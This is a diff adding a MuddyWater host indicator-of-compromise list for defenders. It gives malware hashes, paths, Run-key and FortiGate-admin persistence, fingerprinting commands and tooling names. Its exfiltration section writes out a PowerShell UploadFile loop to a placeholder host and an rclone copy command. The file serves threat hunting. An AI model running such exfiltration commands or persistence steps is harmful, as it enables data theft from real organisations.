@@ -1,0 +1,48 @@
+###############################################################################
+# MuddyWater — HOST / ENDPOINT IOCs            Updated: 2026-06-04
+###############################################################################
+
+## --- File hashes (SHA256) — Tsundere chain ------------------------------
+7ab597ff0b1a5e6916cad1662b49f58231867a1d4fa91a4edf7ecb73c3ec7fe6  reset.ps1 (PowerShell loader)
+c8589ca999526f247db4d3902ade8a85619f8f82338c6230d1b935f413ddcb3d  VfZUSQi6oerKau.js (launcher/persistence)
+bedb882c6e2cf896e14ecf12c90aaa6638f780017d1b8687a40b4a81956e230f  sysuu2etiprun.js (main bot)
+
+## --- Filenames / paths --------------------------------------------------
+reset.ps1
+VfZUSQi6oerKau.js
+sysuu2etiprun.js
+%USERPROFILE%\AppData\Local\Nodejs\         (private Node.js runtime + scripts)
+%USERPROFILE%\AppData\Local\Nodejs\package.json   (deps: ws ^8.18.1, ethers ^6.13.2)
+ConsoleApplicationen.exe                    (ArenaC2 /deliver/6 payload name)
+nfud.aspx                                   (Neo-reGeorg webshell, example name)
+
+## --- Tsundere execution chain -------------------------------------------
+# wscript.exe | powershell.exe  ->  node.exe  ->  *.js from a user-writable path
+#   \AppData\Local\Nodejs\*.js   \Temp\*.js   \ProgramData\*.js
+
+## --- Host-fingerprinting burst (node.exe children via execSync) ---------
+systeminfo  whoami  ipconfig  tasklist  net  net1  nltest  wmic
+
+## --- Implant capabilities (memory/behavior hunting) ---------------------
+# Node.js WebSocket RAT; AES-CBC C2 traffic; execSync host fingerprinting;
+# dynamic RCE via new Function(); EtherHiding C2 resolution (ws://<ip>:3001).
+
+## --- Persistence --------------------------------------------------------
+HKCU\Software\Microsoft\Windows\CurrentVersion\Run   value -> node / .js   (Tsundere)
+HKLM\Software\Microsoft\Windows\CurrentVersion\Run   value -> node / .js
+FortiGate admin account "FortiSetup" (profile super_admin, vdom root)       (initial-access persistence)
+Neo-reGeorg ASPX webshell under web root (e.g. /aspnet_client/.../nfud.aspx)
+
+## --- Other-framework host artifacts -------------------------------------
+KeyC2     : process speaking UDP/1269; SQLite client store
+PersianC2 : calc.exe-derived staged binary with appended SHA256 blob; "exit!!" cmd
+ArenaC2   : uvicorn server; "ArenaReport" decoy; AES-256-CBC traffic
+
+## --- Exfiltration host behavior -----------------------------------------
+powershell  (New-Object System.Net.WebClient).UploadFile("http://<host>/success", <file>)  in a loop
+rclone copy wasabi*:<bucket> putio:<path>
+
+## --- Tooling seen (LOLBins / public tools) ------------------------------
+Neo-reGeorg, resocks, revsocks (SOCKS/WebSocket tunneling)
+owa.py, patator (OWA/SMTP spraying)
+Shodan CLI, Nuclei, subfinder, ffuf, Sudomy, OneForAll, dnsx (recon)
